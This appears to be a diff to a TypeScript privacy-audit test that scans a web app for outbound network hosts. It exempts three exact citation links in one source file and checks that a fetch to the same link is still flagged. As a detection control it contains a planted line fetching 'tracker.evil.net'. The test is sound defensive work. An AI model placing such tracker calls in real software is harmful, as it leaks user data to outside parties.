@@ -396,6 +396,15 @@ describe("W12.4c & W12.4d Legal Claims-vs-Behavior & Data-Processor Audit", () =
       "example.org",
     ]);
 
+    // These editorial citations are rendered as ordinary anchors on /projects.
+    // Allow each exact href only at its source field, never as an egress host.
+    const starterSourceFile = "apps/web/lib/research-starters.ts";
+    const starterCitations = new Set([
+      "https://exoplanetarchive.ipac.caltech.edu/overview/Kepler%2010b",
+      "https://users.cecs.anu.edu.au/~bdm/data/",
+      "https://www.pnas.org/doi/10.1073/pnas.2022377118",
+    ]);
+
     const scanText = (rel: string, text: string) => {
       const scripts: string[] = [];
       const unknown: string[] = [];
@@ -409,9 +418,20 @@ describe("W12.4c & W12.4d Legal Claims-vs-Behavior & Data-Processor Audit", () =
       ) {
         scripts.push(rel);
       }
+      const citationOffsets = new Set<number>();
+      if (rel === starterSourceFile) {
+        for (const citation of text.matchAll(
+          /^\s*source:\s*\{\s*href:\s*"([^"]+)",\s*label:\s*"[^"]+",?\s*\},\s*$/gm,
+        )) {
+          const href = citation[1];
+          if (href && starterCitations.has(href)) {
+            citationOffsets.add(citation.index + citation[0].indexOf(href));
+          }
+        }
+      }
       for (const match of text.matchAll(/https?:\/\/([a-zA-Z0-9.-]+)/g)) {
         const host = match[1]?.toLowerCase() ?? "";
-        if (host && !allowedRuntimeHosts.has(host)) {
+        if (host && !allowedRuntimeHosts.has(host) && !citationOffsets.has(match.index)) {
           unknown.push(`${rel} -> ${host}`);
         }
       }
@@ -431,6 +451,14 @@ describe("W12.4c & W12.4d Legal Claims-vs-Behavior & Data-Processor Audit", () =
       'await fetch("http://tracker.evil.net/p");',
     );
     expect(trackerControl.unknown).toEqual(["planted-egress.ts -> tracker.evil.net"]);
+    const starterCitation = "https://www.pnas.org/doi/10.1073/pnas.2022377118";
+    expect(
+      scanText(starterSourceFile, `source: { href: "${starterCitation}", label: "Paper" },`)
+        .unknown,
+    ).toEqual([]);
+    expect(scanText(starterSourceFile, `await fetch("${starterCitation}");`).unknown).toEqual([
+      `${starterSourceFile} -> www.pnas.org`,
+    ]);
 
     const remoteScriptHits: string[] = [];
     const unknownHostHits: string[] = [];
